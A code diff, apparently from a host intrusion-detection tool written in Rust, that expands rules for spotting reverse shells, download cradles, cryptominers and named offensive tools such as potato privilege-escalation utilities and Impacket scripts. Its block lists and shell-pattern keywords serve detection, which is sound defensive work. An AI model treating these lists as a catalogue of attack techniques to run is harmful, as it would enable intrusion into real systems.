@@ -2,12 +2,18 @@
 //! like an intruder (reverse shells, shells spawned by services, attack
 //! tools, execution from world-writable or deleted paths, ...).
 
-use super::shells;
+use super::extended::code::{self, Given};
+use super::extended::secrets::names::reads_text;
+use super::extended::{same_program, without_numbers};
+use super::line::{self, Sockets};
+use super::windows::commands;
+use super::{memory, same_key, shells};
 use crate::config::Config;
 use crate::util::basename;
 use std::collections::{BTreeSet, HashMap, HashSet, VecDeque};
 #[cfg(target_os = "linux")]
 use std::path::PathBuf;
+use std::sync::Mutex;
 use std::time::{Duration, Instant};
 use tripvex_common::{Finding, ProcInfo, Severity};
 
@@ -99,6 +105,54 @@ const TOOLS_HIGH: &[&str] = &[
     "crackmapexec",
     "nxc",
     "sliver",
+    // From a service's account to SYSTEM
+    "printspoofer",
+    "godpotato",
+    "juicypotato",
+    "sweetpotato",
+    "roguepotato",
+    "rottenpotato",
+    "badpotato",
+    "efspotato",
+    "sharpefspotato",
+    "localpotato",
+    "coercedpotato",
+    "petitpotato",
+    "sigmapotato",
+    "deadpotato",
+    "dcompotato",
+    "printnotifypotato",
+    "genericpotato",
+    "remotepotato",
+    "petitpotam",
+    "adaptix",
+    "neoreg",
+    "impacket-",
+];
+/// The same, for names that other words begin with: a letter after it makes
+/// it another one.
+const TOOLS_HIGH_WORD: &[&str] = &["fscan"];
+/// Administrators and monitoring use these as well.
+const TOOLS_MEDIUM: &[&str] = &["nmap", "nuclei", "ffuf"];
+/// Scripts of Impacket and the like that Python runs. The names of the first
+/// mean nothing else.
+const SCRIPTS_HIGH: &[&str] = &[
+    "secretsdump.py",
+    "wmiexec.py",
+    "smbexec.py",
+    "ntlmrelayx.py",
+    "getuserspns.py",
+    "getnpusers.py",
+    "petitpotam.py",
+    "neoreg.py",
+];
+/// Somebody's own script may be called this.
+const SCRIPTS_MEDIUM: &[&str] = &[
+    "psexec.py",
+    "atexec.py",
+    "dcomexec.py",
+    "ticketer.py",
+    "mssqlclient.py",
 ];
 
 /// Programs in places ordinary users can write to are not system services.
@@ -133,6 +187,13 @@ pub(super) fn matches_any(name: &str, list: &[&str]) -> bool {
         .any(|s| name == *s || (s.len() >= 5 && name.starts_with(s)))
 }
 
+fn called_like(name: &str, list: &[&str]) -> bool {
+    list.iter().any(|s| {
+        name.strip_prefix(s)
+            .is_some_and(|rest| !rest.starts_with(char::is_alphabetic))
+    })
+}
+
 pub(super) fn is_shell(name: &str) -> bool {
     SHELLS.contains(&name)
 }
@@ -159,11 +220,16 @@ fn is_shell_script(p: &ProcInfo) -> bool {
     is_shell(&program)
 }
 
+/// Programs that say only in their arguments what they are.
+pub(super) fn is_java(name: &str) -> bool {
+    matches!(name, "java" | "jsvc")
+}
+
 /// Java web servers run as `java` (or Commons Daemon's `jsvc`), so the
 /// "tomcat" entry in `WEB_SERVICES` only matches on Windows (Tomcat9.exe).
 /// Recognise Tomcat on Unix by its main class.
 fn is_java_web_server(name: &str, cmdline: &str) -> bool {
-    matches!(name, "java" | "jsvc") && cmdline.to_ascii_lowercase().contains("org.apache.catalina")
+    is_java(name) && cmdline.to_ascii_lowercase().contains("org.apache.catalina")
 }
 
 /// A network service, by the file it runs, which it cannot make up.
@@ -222,17 +288,51 @@ fn known_service(name: &str, cmdline: &str) -> Option<bool> {
 /// its process and that of its program. The first is the one to suggest: the
 /// program's where the process has a name of its own. (Samba 4.22 calls the
 /// process of each client `smbd[192.0.2.10]`.)
-fn listed_as(a: &ProcInfo) -> Vec<String> {
+pub(super) fn listed_as(a: &ProcInfo) -> Vec<String> {
     let name = norm_name(&a.name);
     let program = norm_name(program_name(&a.exe));
-    let is_one = known_service(&program, "").is_some() && !runs_any_code(&program);
-    if !is_one || program == name {
+    if unnamed_node(&name, &program) {
+        return vec![program, name];
+    }
+    let its_own = !program.is_empty() && !runs_any_code(&program) && !is_shell(&program);
+    if !its_own || program == name {
         vec![name]
-    } else if known_service(&name, &a.cmdline).is_some() {
+    } else if known_service(&program, "").is_none() || known_service(&name, &a.cmdline).is_some() {
         vec![name, program]
     } else {
         vec![program, name]
     }
+}
+
+/// Node.js calls itself this from version 24 on, until the application gives
+/// it a title.
+fn unnamed_node(name: &str, program: &str) -> bool {
+    matches!(name, "mainthread" | "node-mainthread") && matches!(program, "node" | "nodejs")
+}
+
+/// Did the administrator name this one (`detect.service_names`), by its
+/// process or its program? One that runs any code is not what it runs: `npm`
+/// is node too, and its work is to start shells.
+fn named_by_config(name: &str, program: &str, cfg: &Config) -> bool {
+    let by_program = !program.is_empty() && !runs_any_code(program) || unnamed_node(name, program);
+    let mut names = cfg.detect.service_names.iter().map(|s| norm_name(s));
+    names.any(|s| s == name || by_program && s == program)
+}
+
+/// Those running that `detect.service_names` covers by their program alone,
+/// for the log. (Until 0.8.0 it went by the process name.)
+pub fn named_by_program(procs: &[ProcInfo], cfg: &Config) -> Vec<String> {
+    if cfg.detect.service_names.is_empty() {
+        return Vec::new();
+    }
+    let newly = |p: &&ProcInfo| {
+        let (name, program) = (norm_name(&p.name), norm_name(program_name(&p.exe)));
+        named_by_config(&name, &program, cfg) && !named_by_config(&name, "", cfg)
+    };
+    // (Whoever started it chose both.)
+    let plain = |s: &str| crate::state::plain(s, 100);
+    let say = |p: &ProcInfo| format!("{} (pid {}, {})", plain(&p.name), p.pid, plain(&p.exe));
+    procs.iter().filter(newly).map(say).collect()
 }
 
 /// Who started a service: the system, or somebody with an account here?
@@ -262,11 +362,7 @@ struct Service {
 fn service(a: &ProcInfo, by: StartedBy, cfg: &Config) -> Option<Service> {
     let name = norm_name(&a.name);
     let program = norm_name(program_name(&a.exe));
-    let extra = cfg
-        .detect
-        .service_names
-        .iter()
-        .any(|s| norm_name(s) == name);
+    let extra = named_by_config(&name, &program, cfg);
     // Anyone can name a program of their own "nginx", and package scripts are
     // named after the service they belong to. (Whatever started the script is
     // still looked at.)
@@ -370,6 +466,89 @@ fn started_by(a: &ProcInfo) -> StartedBy {
     }
 }
 
+/// Where something that the system started lives, as only root can say.
+#[derive(Clone, Debug, PartialEq, Eq)]
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+pub(super) enum Home {
+    /// A systemd unit. In a guest its name has that of the guest in front.
+    Unit(String),
+    /// A container for one application, by its id.
+    Container(String),
+    /// A guest system (LXC, systemd-nspawn) or, without a name, this host:
+    /// what is in it belongs to no unit.
+    System(String),
+}
+
+/// Where this service lives, if the system started it and it is there for
+/// nobody in particular.
+#[cfg(target_os = "linux")]
+pub(super) fn system_service(a: &ProcInfo) -> Option<Home> {
+    if started_by(a) != StartedBy::System {
+        return None;
+    }
+    // (All of root's counts as the system's there, also what root started at
+    // a prompt.)
+    let read = |f: &str| crate::util::read_lossy(format!("/proc/{}/{}", a.pid, f));
+    let home = home_of(&read("cgroup").unwrap_or_default())?;
+    let login = read("loginuid").and_then(|l| l.trim().parse::<u32>().ok());
+    let stat = read("stat")?;
+    let same = parse_stat(&stat).is_some_and(|(_, _, start)| start == a.start);
+    // (Containers can have a terminal nobody sits at, and only root starts one.)
+    let own = matches!(home, Home::Container(_));
+    let by_hand = login.is_some_and(|l| l != u32::MAX) || has_terminal(&stat);
+    (same && (own || !by_hand)).then_some(home)
+}
+
+#[cfg(not(target_os = "linux"))]
+pub(super) fn system_service(_a: &ProcInfo) -> Option<Home> {
+    None
+}
+
+/// The same going by its control groups, as in /proc/<pid>/cgroup.
+#[cfg(any(target_os = "linux", test))]
+fn home_of(cgroup: &str) -> Option<Home> {
+    let paths = || {
+        let path = cgroup.lines().filter_map(|l| l.splitn(3, ':').nth(2));
+        path.map(|p| p.split('/').filter(|c| !c.is_empty()).collect::<Vec<_>>())
+    };
+    let any = |is: &dyn Fn(&str) -> bool| paths().any(|p| p.iter().any(|c| is(c)));
+    if any(&|c| c == "user.slice") {
+        // (`su app` in an init script.)
+        return any(&|c| c.starts_with("session-c")).then(|| Home::System(String::new()));
+    }
+    if any(&|c| runs_for_people(c) || manages_the_host(c)) {
+        return None;
+    }
+    let clip = |s: String| crate::util::clip(&s, 160);
+    let id = |c: &&str| {
+        let hex = |w: &&str| w.len() == 64 && w.bytes().all(|b| b.is_ascii_hexdigit());
+        c.split(['-', '.']).find(hex).map(str::to_string)
+    };
+    if let Some(id) = paths().find_map(|p| p.iter().find_map(id)) {
+        return Some(Home::Container(id));
+    }
+    let unit = |p: &[&str]| {
+        p.iter()
+            .rfind(|c| c.ends_with(".service"))
+            .map(|u| u.to_string())
+    };
+    for p in paths() {
+        let Some(i) = p.iter().position(|c| is_container(c)) else {
+            continue;
+        };
+        // (/lxc/101/ns/system.slice/x.service, /lxc.payload.web/...)
+        let bare = ["lxc", "lxc.payload", "lxc.monitor", "machine.slice"].contains(&p[i]);
+        let end = (i + 1 + usize::from(bare)).min(p.len());
+        let guest = p[i..end].join("/");
+        return Some(match unit(&p[end..]) {
+            Some(u) => Home::Unit(clip(format!("{}/{}", guest, u))),
+            None => Home::System(clip(guest)),
+        });
+    }
+    let unit = paths().find_map(|p| unit(&p));
+    Some(unit.map_or(Home::System(String::new()), |u| Home::Unit(clip(u))))
+}
+
 /// `ps` tells the account, and nothing about how the process came about.
 #[cfg(target_os = "macos")]
 fn started_by(a: &ProcInfo) -> StartedBy {
@@ -421,21 +600,29 @@ fn started_by(a: &ProcInfo) -> StartedBy {
     StartedBy::Unsure
 }
 
-/// The account a process runs under, as Windows writes it in memory (a SID).
+/// What Windows says about the rights a process runs with. `size`: the bytes
+/// of the answer. Where it always has the same number, Windows wants to be
+/// given just that number, and answers nothing where there is room for more.
+/// `read` gets what it answered.
 #[cfg(windows)]
-fn account_of(pid: u32) -> Option<Vec<u8>> {
+fn token<T>(
+    pid: u32,
+    class: windows_sys::Win32::Security::TOKEN_INFORMATION_CLASS,
+    size: usize,
+    read: impl FnOnce(&[u64; 32]) -> T,
+) -> Option<T> {
     use windows_sys::Win32::Foundation::CloseHandle;
-    use windows_sys::Win32::Security::{
-        GetLengthSid, GetTokenInformation, TokenUser, TOKEN_QUERY, TOKEN_USER,
-    };
+    use windows_sys::Win32::Security::{GetTokenInformation, TOKEN_QUERY};
     use windows_sys::Win32::System::Threading::{
         OpenProcess, OpenProcessToken, PROCESS_QUERY_LIMITED_INFORMATION,
     };
-    let mut sid = None;
-    // SAFETY: plain Win32 calls. The buffer is aligned for TOKEN_USER and
-    // larger than the largest one (a SID has 68 bytes at most); the SID is
-    // read only after the call that fills it in has succeeded; the handles
-    // are closed.
+    // Larger than the largest answer asked for here: a TOKEN_USER with its SID
+    // (68 bytes at most).
+    let mut buf = [0u64; 32];
+    let size = size.min(std::mem::size_of_val(&buf)) as u32;
+    let mut ok = 0;
+    // SAFETY: plain Win32 calls. The buffer is no smaller than what it is given
+    // with, and the handles are closed.
     unsafe {
         let process = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, 0, pid);
         if process.is_null() {
@@ -443,19 +630,47 @@ fn account_of(pid: u32) -> Option<Vec<u8>> {
         }
         let mut token = std::ptr::null_mut();
         if OpenProcessToken(process, TOKEN_QUERY, &mut token) != 0 {
-            let mut buf = [0u64; 32];
             let mut n = 0;
-            let size = std::mem::size_of_val(&buf) as u32;
-            if GetTokenInformation(token, TokenUser, buf.as_mut_ptr().cast(), size, &mut n) != 0 {
-                let user = (*buf.as_ptr().cast::<TOKEN_USER>()).User.Sid;
-                let len = GetLengthSid(user) as usize;
-                sid = Some(std::slice::from_raw_parts(user.cast::<u8>(), len).to_vec());
-            }
+            ok = GetTokenInformation(token, class, buf.as_mut_ptr().cast(), size, &mut n);
             CloseHandle(token);
         }
         CloseHandle(process);
     }
-    sid
+    (ok != 0).then(|| read(&buf))
+}
+
+/// The account a process runs under, as Windows writes it in memory (a SID).
+#[cfg(windows)]
+fn account_of(pid: u32) -> Option<Vec<u8>> {
+    use windows_sys::Win32::Security::{GetLengthSid, TokenUser, TOKEN_USER};
+    token(pid, TokenUser, usize::MAX, |buf| {
+        // SAFETY: Windows filled in a TOKEN_USER, for which the buffer is
+        // aligned, and its SID lies in the same buffer.
+        unsafe {
+            let user = (*buf.as_ptr().cast::<TOKEN_USER>()).User.Sid;
+            let len = GetLengthSid(user) as usize;
+            std::slice::from_raw_parts(user.cast::<u8>(), len).to_vec()
+        }
+    })
+}
+
+/// Does it run with the rights of an administrator, switched on?
+#[cfg(windows)]
+pub(super) fn elevated(pid: u32) -> Option<bool> {
+    use windows_sys::Win32::Security::{TokenElevation, TOKEN_ELEVATION};
+    // (One number of 32 bits.)
+    let size = std::mem::size_of::<TOKEN_ELEVATION>();
+    token(pid, TokenElevation, size, |buf| buf[0] as u32 != 0)
+}
+
+#[cfg(not(windows))]
+pub(super) fn elevated(_pid: u32) -> Option<bool> {
+    None
+}
+
+/// Did the system start this service, and not somebody with an account here?
+pub(super) fn system_started(service: &ProcInfo) -> bool {
+    started_by(service) == StartedBy::System
 }
 
 /// SYSTEM, LOCAL SERVICE and NETWORK SERVICE (S-1-5-18 to 20), and those that
@@ -494,8 +709,8 @@ fn services_started_by<'a>(
 }
 
 /// The same program, also when an upgrade replaces its file meanwhile?
-#[cfg(any(target_os = "linux", test))]
-fn same_file(a: &str, b: &str) -> bool {
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+pub(super) fn same_file(a: &str, b: &str) -> bool {
     fn path(e: &str) -> &str {
         e.trim_end_matches(" (deleted)")
             .trim_end_matches(".dpkg-tmp")
@@ -521,8 +736,8 @@ fn same_service(a: &ProcInfo, name: &str, exe: &str) -> bool {
 /// Does this program, which runs under another account than the service below
 /// it, start services? Others that change to an account run what somebody
 /// with that account tells them to: a mail server a filter, for example.
-#[cfg(any(target_os = "linux", test))]
-fn starts_services(name: &str, exe: &str) -> bool {
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+pub(super) fn starts_services(name: &str, exe: &str) -> bool {
     const EXACT: &[&str] = &[
         "init",
         "systemd",
@@ -681,6 +896,42 @@ fn runs_for_people(unit: &str) -> bool {
         return false;
     };
     let name = name.split('@').next().unwrap_or(name);
+    UNITS.iter().any(|u| match u.strip_suffix('*') {
+        Some(start) => name.starts_with(start),
+        None => name == *u,
+    })
+}
+
+/// systemd units that manage this host or watch over it: starting programs is
+/// their work. `*`: whatever follows.
+#[cfg(any(target_os = "linux", test))]
+fn manages_the_host(unit: &str) -> bool {
+    const UNITS: &[&str] = &[
+        "pve*",
+        "pmg*",
+        "proxmox-*",
+        "spiceproxy*",
+        "salt-*",
+        "puppet*",
+        "pcsd*",
+        "k3s*",
+        "rke2*",
+        "kubelet*",
+        "munin-node*",
+        "check-mk-agent*",
+        "nrpe*",
+        "nagios*",
+        "icinga*",
+        "zabbix*",
+        "netdata*",
+        "splunk*",
+        "datadog-agent*",
+        "wazuh*",
+    ];
+    let Some(name) = unit.strip_suffix(".service") else {
+        return false;
+    };
+    let name = name.to_ascii_lowercase();
     UNITS.iter().any(|u| match u.strip_suffix('*') {
         Some(start) => name.starts_with(start),
         None => name == *u,
@@ -931,54 +1182,147 @@ fn has_cmd(c: &str, cmd: &str) -> bool {
     })
 }
 
+/// How PHP and Ruby run what came over a socket.
+const RUNS_WHAT_CAME: &[&str] = &[
+    "exec",
+    "system",
+    "passthru",
+    "popen",
+    "proc_open",
+    "spawn",
+    "eval",
+    "assert",
+    "/bin/",
+    "`",
+];
+const RUBY_RUNS: &[&str] = &["%x", "open3", "pty."];
+/// (`eval { ... }` catches errors.)
+const PERL_RUNS: &[&str] = &[
+    "exec",
+    "system",
+    "`",
+    "qx",
+    "eval $",
+    "eval <",
+    "open(stdin",
+    "open stdin",
+    "fdopen",
+];
+const PYTHON_RUNS: &[&str] = &[
+    "subprocess",
+    "pty.",
+    "dup2",
+    "/bin/",
+    "popen",
+    "system(",
+    "exec(",
+    "execl",
+    "execv",
+    "spawn",
+    "getoutput",
+    "eval(",
+];
+/// How Python joins its socket to what it starts. Without one of these it
+/// connects and starts something, as when it waits for a database.
+const PYTHON_JOINS: &[&str] = &[
+    "recv", "makefile", "fileno", "dup2", "stdin", "pty.", "rfile", "<&", ">&",
+];
+
+/// Does this program join a shell to the network, going by what it was given?
+/// `reads`: code for its standard input. `sent_on`: what it prints goes to a
+/// shell.
+fn joins_a_shell(program: &str, args: &[&str], reads: &str, sent_on: bool) -> Option<&'static str> {
+    let given = format!("{} {}", args.join(" "), reads).to_ascii_lowercase();
+    let has = |s: &str| given.contains(s);
+    let any = |words: &[&str]| words.iter().any(|w| given.contains(w));
+    if program.starts_with("socat")
+        && (has("exec:") || has("system:"))
+        && any(&["tcp", "openssl", "udp"])
+    {
+        return Some("socat bridging a program to the network");
+    }
+    // Without its stream, or the socket below it, only the port is tried.
+    if matches!(program, "powershell" | "pwsh")
+        && has("net.sockets.tcpclient")
+        && any(&["getstream", ".client"])
+    {
+        return Some("PowerShell TCP client shell");
+    }
+    // Only code from the command line: what a script is given is text. And a
+    // socket alone is a question about the network, as in a health check. A
+    // shell needs a program at its end as well.
+    if reads.is_empty() && !matches!(code::given(program, args), Some((Given::Code(_), _))) {
+        return None;
+    }
+    let is = |interpreter: &str| program.starts_with(interpreter);
+    if is("python") && has("socket") && (sent_on || any(PYTHON_RUNS) && any(PYTHON_JOINS)) {
+        return Some("python socket shell one-liner");
+    }
+    if is("perl") && has("socket") && (sent_on || any(PERL_RUNS)) {
+        return Some("perl socket shell one-liner");
+    }
+    if is("php") && has("fsockopen") && (sent_on || any(RUNS_WHAT_CAME)) {
+        return Some("php socket shell one-liner");
+    }
+    if is("ruby") && has("tcpsocket") && (sent_on || any(RUNS_WHAT_CAME) || any(RUBY_RUNS)) {
+        return Some("ruby socket shell one-liner");
+    }
+    None
+}
+
 /// Returns a description when the command line looks like a reverse shell.
 /// `cmdline` is the raw command line: netcat's `-c`/`-e` (run a program) and
 /// `-C` (send CRLF) differ only in case.
+///
+/// Only a shell runs such a line, and only what is not in quotes there, and
+/// only the program itself understands such arguments. Any other is given
+/// text: somebody looks for `bash -i >& /dev/tcp/...` in the documents of an
+/// application.
 pub fn reverse_shell(name: &str, cmdline: &str) -> Option<&'static str> {
-    let c = cmdline.to_ascii_lowercase();
-    let has = |s: &str| c.contains(s);
-    if (has("/dev/tcp/") || has("/dev/udp/")) && (has(">&") || has("<>") || has("<&")) {
-        return Some("shell redirected to a /dev/tcp network socket");
+    // (`busybox sh -c ...`)
+    if matches!(name, "busybox" | "toybox") {
+        let (_, rest) = cmdline.trim_start().split_once(' ')?;
+        let name = norm_name(basename(rest.split_whitespace().next()?));
+        return reverse_shell(&name, rest).filter(|_| !name.ends_with("box"));
     }
+    let words: Vec<&str> = cmdline.split_whitespace().collect();
     let raw = |s: &str| cmdline.contains(s);
     if matches!(
         name,
         "nc" | "ncat" | "netcat" | "nc.traditional" | "nc.openbsd"
-    ) && (raw(" -e ") || raw(" -c ") || has("--exec") || has("--sh-exec"))
+    ) && (raw(" -e ") || raw(" -c ") || raw("--exec") || raw("--sh-exec"))
     {
         return Some("netcat running a program for a remote peer");
     }
-    if has("mkfifo") && (has_cmd(&c, "nc") || has_cmd(&c, "ncat") || has_cmd(&c, "telnet")) {
+    let text = match name {
+        // (A shell on the other side runs it.)
+        "ssh" => line::of_ssh(cmdline)?,
+        // (It has other quotes, and a path in it has backslashes.)
+        "cmd" => {
+            let c = cmdline.to_ascii_lowercase();
+            let given = c.split_once("/c ").or(c.split_once("/k "))?.1;
+            let at = ["powershell", "pwsh"].iter().find_map(|p| given.find(p))?;
+            return joins_a_shell("powershell", &[&given[at..]], "", false);
+        }
+        _ if line::is_unix(name) => line::of_shell(cmdline)?,
+        _ => return joins_a_shell(name, words.get(1..)?, "", false),
+    };
+    let redirects = [">&", "<>", "<&"].iter().any(|r| text.contains(r));
+    match line::sockets(text) {
+        Sockets::Runs => return Some("shell redirected to a /dev/tcp network socket"),
+        Sockets::Talks if redirects => {
+            return Some("shell redirected to a /dev/tcp network socket")
+        }
+        _ => {}
+    }
+    let c = line::without_text(text).to_ascii_lowercase();
+    if c.contains("mkfifo") && ["nc", "ncat", "telnet"].iter().any(|n| has_cmd(&c, n)) {
         return Some("named-pipe netcat shell");
     }
-    if has("socat")
-        && (has("exec:") || has("system:"))
-        && (has("tcp") || has("openssl") || has("udp"))
-    {
-        return Some("socat bridging a program to the network");
-    }
-    // Interpreter one-liners: only when the process is that interpreter or a
-    // shell wrapping it, so an editor or grep with these words is ignored.
-    let runs = |interp: &str| has(interp) && (name.starts_with(interp) || is_shell(name));
-    if runs("python")
-        && has("socket")
-        && (has("subprocess") || has("pty.spawn") || has("dup2") || has("/bin/sh"))
-    {
-        return Some("python socket shell one-liner");
-    }
-    if runs("perl") && has("socket") && (has("exec") || has("open(stdin")) {
-        return Some("perl socket shell one-liner");
-    }
-    if runs("php") && has("fsockopen") {
-        return Some("php socket shell one-liner");
-    }
-    if runs("ruby") && has("tcpsocket") {
-        return Some("ruby socket shell one-liner");
-    }
-    if has("net.sockets.tcpclient") {
-        return Some("PowerShell TCP client shell");
-    }
-    None
+    line::programs(text).iter().find_map(|r| {
+        let args: Vec<&str> = r.args.iter().map(String::as_str).collect();
+        joins_a_shell(&r.name, &args, &r.reads, r.sent_on)
+    })
 }
 
 /// The words of the command `text` begins with, up to where that command
@@ -1185,13 +1529,12 @@ pub fn lolbin(name: &str, cmdline: &str) -> Option<&'static str> {
     let has = |s: &str| c.contains(s);
     match name {
         "powershell" | "pwsh" => {
-            if has(" -enc") || has("-encodedcommand") || has("frombase64string") {
+            let code = commands::encoded(cmdline);
+            let hides = code.is_some_and(|code| !commands::opens_a_page(&code));
+            if has("frombase64string") || hides {
                 return Some("PowerShell running an encoded command");
             }
-            if has("downloadstring")
-                || has("downloadfile")
-                || (has("invoke-webrequest") && has("iex"))
-            {
+            if has("downloadstring") || has("downloadfile") || commands::cradle(cmdline) {
                 return Some("PowerShell download cradle");
             }
         }
@@ -1208,7 +1551,12 @@ pub fn lolbin(name: &str, cmdline: &str) -> Option<&'static str> {
         "bitsadmin" if has("/transfer") => return Some("bitsadmin download"),
         _ => {}
     }
-    if is_shell(name) || name == "curl" || name == "wget" {
+    // (What curl or a script is given is no command, and neither is what
+    // stands in quotes: it can be what a visitor typed.)
+    if line::is_unix(name) {
+        return piped_code(&line::without_text(line::of_shell(cmdline)?));
+    }
+    if is_shell(name) {
         return piped_code(cmdline);
     }
     None
@@ -1284,18 +1632,24 @@ fn clears_event_log(name: &str, c: &str) -> bool {
     }
 }
 
+/// A folder of Windows where everybody can put files.
+pub(super) fn open_place(path: &str) -> bool {
+    let p = path.to_ascii_lowercase();
+    [
+        "\\users\\public\\",
+        "\\windows\\temp\\",
+        "\\$recycle.bin\\",
+        "\\perflogs\\",
+    ]
+    .iter()
+    .any(|d| p.contains(d))
+}
+
 fn suspicious_path(exe: &str) -> Option<Severity> {
     let e = exe.to_ascii_lowercase();
     if cfg!(windows) {
-        for p in [
-            "\\users\\public\\",
-            "\\windows\\temp\\",
-            "\\$recycle.bin\\",
-            "\\perflogs\\",
-        ] {
-            if e.contains(p) {
-                return Some(Severity::High);
-            }
+        if open_place(exe) {
+            return Some(Severity::High);
         }
         if e.contains("\\appdata\\local\\temp\\") {
             return Some(Severity::Medium);
@@ -1378,6 +1732,130 @@ pub(super) fn base(rule: &str, sev: Severity, title: String, p: &ProcInfo) -> Fi
         .ev("user", &p.user)
 }
 
+/// Is it told to mine for a pool? Programs that read or pass on text can be
+/// given such an address by whoever looks for it.
+fn joins_a_pool(name: &str, p: &ProcInfo) -> bool {
+    const POOL: &[&str] = &["stratum+tcp://", "stratum+ssl://"];
+    /// Web sites that look something up for everybody use these.
+    const LOOKS_UP: &[&str] = &[
+        "whois",
+        "host",
+        "nslookup",
+        "dig",
+        "ping",
+        "ping6",
+        "traceroute",
+        "tracepath",
+        "mtr",
+        "ffprobe",
+        "yt-dlp",
+        "youtube-dl",
+    ];
+    const OPTIONS: &[&str] = &[
+        "-o",
+        "-p",
+        "-f",
+        "-url",
+        "--url",
+        "-pool",
+        "--pool",
+        "--server",
+        "-uri",
+        "--uri",
+        "--stratum",
+        "--host",
+    ];
+    let named = |w: &str| POOL.iter().any(|s| w.to_ascii_lowercase().starts_with(s));
+    let text = || is_shell(name) || reads_text(name) || LOOKS_UP.contains(&name);
+    if !POOL
+        .iter()
+        .any(|s| p.cmdline.to_ascii_lowercase().contains(s))
+        || text()
+    {
+        return false;
+    }
+    let args = real_arguments(p);
+    let args = args.unwrap_or_else(|| p.cmdline.split_whitespace().map(str::to_string).collect());
+    let option = |w: &str| OPTIONS.contains(&w.to_ascii_lowercase().as_str());
+    args.len() == 2 && named(&args[1])
+        || args.windows(2).any(|w| option(&w[0]) && named(&w[1]))
+        || (args.iter()).any(|w| {
+            w.split_once('=')
+                .is_some_and(|(o, to)| option(o) && named(to))
+        })
+}
+
+/// Does `proc.attack_tool` report this program, and how bad is that?
+pub(super) fn attack_tool(p: &ProcInfo, cfg: &Config) -> Option<Severity> {
+    let (name, tool_name) = (norm_name(&p.name), norm_name(basename(&p.exe)));
+    let extra_bad = cfg.detect.bad_process_names.iter().any(|b| {
+        let b = norm_name(b);
+        b == name || b == tool_name
+    });
+    if extra_bad
+        || matches_any(&name, TOOLS_CRITICAL)
+        || matches_any(&tool_name, TOOLS_CRITICAL)
+        || joins_a_pool(&name, p)
+    {
+        return Some(Severity::Critical);
+    }
+    let high = |n: &str| matches_any(n, TOOLS_HIGH) || called_like(n, TOOLS_HIGH_WORD);
+    (high(&name) || high(&tool_name)).then_some(Severity::High)
+}
+
+/// Stands for what is more than is read. (No argument can have this in it.)
+pub(super) const CUT: &str = "\0";
+
+/// The arguments of a process one by one, its name first, as the program got
+/// them. `None`: it has ended or runs something else by now, or this system
+/// only tells the whole line.
+#[cfg(target_os = "linux")]
+pub(super) fn real_arguments(p: &ProcInfo) -> Option<Vec<String>> {
+    const MOST: usize = 256;
+    let b = crate::util::read_capped(format!("/proc/{}/cmdline", p.pid), CMDLINE)?;
+    let stat = crate::util::read_lossy(format!("/proc/{}/stat", p.pid))?;
+    let (_, _, start) = parse_stat(&stat)?;
+    // (`sh -c "exec x"` is `x` a moment later, in the same process.)
+    let same = one_line(&b).starts_with(p.cmdline.trim_end_matches("..."));
+    if b.is_empty() || p.start == 0 || start != p.start || !same {
+        return None;
+    }
+    let mut all = b.strip_suffix(b"\0").unwrap_or(&b).split(|c| *c == 0);
+    let arg = |a: &[u8]| crate::util::clip(&String::from_utf8_lossy(a), 1000);
+    let mut out: Vec<String> = all.by_ref().take(MOST).map(arg).collect();
+    if all.next().is_some() || b.len() as u64 == CMDLINE {
+        out.push(CUT.into());
+    }
+    Some(out)
+}
+
+/// (Windows only has the line. In it, what has a space is quoted.)
+#[cfg(not(target_os = "linux"))]
+pub(super) fn real_arguments(p: &ProcInfo) -> Option<Vec<String>> {
+    (cfg!(windows) && !p.cmdline.is_empty()).then(|| quoted_words(&p.cmdline))
+}
+
+#[cfg(any(not(target_os = "linux"), test))]
+fn quoted_words(line: &str) -> Vec<String> {
+    let mut out = Vec::new();
+    let (mut word, mut inside, mut any) = (String::new(), false, false);
+    let mut chars = line.chars().chain([' ']).peekable();
+    while let Some(c) = chars.next() {
+        match c {
+            '\\' if chars.peek() == Some(&'"') => word.extend(chars.next()),
+            '"' => (inside, any) = (!inside, true),
+            c if c.is_whitespace() && !inside => {
+                if any || !word.is_empty() {
+                    out.push(std::mem::take(&mut word));
+                }
+                any = false;
+            }
+            c => word.push(c),
+        }
+    }
+    out
+}
+
 /// Evaluate every process rule against one process. Pure, so it is testable.
 /// `by`: who started each of the ancestors, as far as that was asked.
 fn evaluate_by(
@@ -1413,13 +1891,14 @@ fn evaluate_on(
                 .allow
                 .process_paths
                 .iter()
-                .any(|pre| p.exe.starts_with(pre.as_str())))
+                .any(|pre| below(&p.exe, pre, cfg!(windows))))
     {
         return out;
     }
     let c = p.cmdline.to_ascii_lowercase();
+    let line = line::of_process(p);
 
-    if let Some(why) = reverse_shell(&name, &p.cmdline) {
+    if let Some(why) = reverse_shell(&name, &line) {
         out.push(
             base("proc.reverse_shell", Severity::Critical, format!("Reverse shell: {} (pid {})", p.name, p.pid), p)
                 .detail(format!("Command line matches a reverse-shell pattern: {}. This hands an interactive shell to a remote machine.", why)),
@@ -1470,22 +1949,13 @@ fn evaluate_on(
         }
     }
 
-    let tool_name = norm_name(basename(&p.exe));
-    let extra_bad = cfg.detect.bad_process_names.iter().any(|b| {
-        let b = norm_name(b);
-        b == name || b == tool_name
-    });
-    if extra_bad
-        || matches_any(&name, TOOLS_CRITICAL)
-        || matches_any(&tool_name, TOOLS_CRITICAL)
-        || c.contains("stratum+tcp://")
-        || c.contains("stratum+ssl://")
-    {
+    let (tool, tool_name) = (attack_tool(p, cfg), norm_name(basename(&p.exe)));
+    if tool == Some(Severity::Critical) {
         out.push(
             base("proc.attack_tool", Severity::Critical, format!("Known malicious tool running: {} (pid {})", p.name, p.pid), p)
                 .detail("The process name or command line matches a known cryptominer, credential dumper or implant."),
         );
-    } else if matches_any(&name, TOOLS_HIGH) || matches_any(&tool_name, TOOLS_HIGH) {
+    } else if tool.is_some() {
         out.push(
             base(
                 "proc.attack_tool",
@@ -1497,6 +1967,14 @@ fn evaluate_on(
                 p,
             )
             .detail("The process name matches a well-known offensive security tool."),
+        );
+    } else if let Some(f) = tool_script(p) {
+        out.push(f);
+    } else if called_like(&name, TOOLS_MEDIUM) || called_like(&tool_name, TOOLS_MEDIUM) {
+        out.push(
+            base("proc.attack_tool", Severity::Medium, format!("Network scanner running: {} (pid {})", p.name, p.pid), p)
+                .key(same_key(&["scanner", &name, &same_program(&p.exe)]))
